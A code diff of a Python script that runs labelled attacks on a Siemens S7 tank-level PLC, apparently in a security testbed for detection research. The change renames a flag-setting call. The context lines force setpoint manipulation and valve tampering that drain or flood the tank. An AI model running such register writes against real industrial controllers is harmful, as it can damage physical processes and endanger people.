@@ -31,7 +31,7 @@ def fetch_json(url: str, timeout: float = 1.5) -> dict | None:
 
 def restore_plc(client: S7Client) -> None:
     """Guarantee safe clean operational defaults on DB_LevelCtrl."""
-    client.set_flags(system_running=True, override_setpoint=False, override_valves=False)
+    client.set_overrides(system_running=True, override_setpoint=False, override_valves=False)
     client.write_real(14, 0.0)  # Level_Bias = 0.0
     client.write_real(18, 0.0)  # Flow_Bias = 0.0
     client.write_real(2, 5.0)   # Setpoint = 5.0V (150 cm)
@@ -134,16 +134,16 @@ def run_attack(plc_host: str, api_url: str, mode: str, duration: float) -> None:
             restore_plc(client)
             monitor_window(client, api_url, attack_name="Benign Steady Control", duration_sec=duration)
         elif mode == "setpoint_high":
-            client.set_flags(system_running=True, override_setpoint=True, override_valves=False)
+            client.set_overrides(system_running=True, override_setpoint=True, override_valves=False)
             client.write_real(2, 9.2)
             monitor_window(client, api_url, attack_name="Setpoint_Manipulation (SP=9.2V)", duration_sec=duration)
         elif mode == "actuator_drain":
-            client.set_flags(system_running=True, override_setpoint=False, override_valves=True)
+            client.set_overrides(system_running=True, override_setpoint=False, override_valves=True)
             client.write_real(22, 0.0)
             client.write_real(26, 8.5)
             monitor_window(client, api_url, attack_name="Actuator_Tampering (Forced Drain)", duration_sec=duration)
         elif mode == "actuator_flood":
-            client.set_flags(system_running=True, override_setpoint=False, override_valves=True)
+            client.set_overrides(system_running=True, override_setpoint=False, override_valves=True)
             client.write_real(22, 10.0)
             client.write_real(26, 0.0)
             monitor_window(client, api_url, attack_name="Actuator_Tampering (Forced Overflow)", duration_sec=duration)
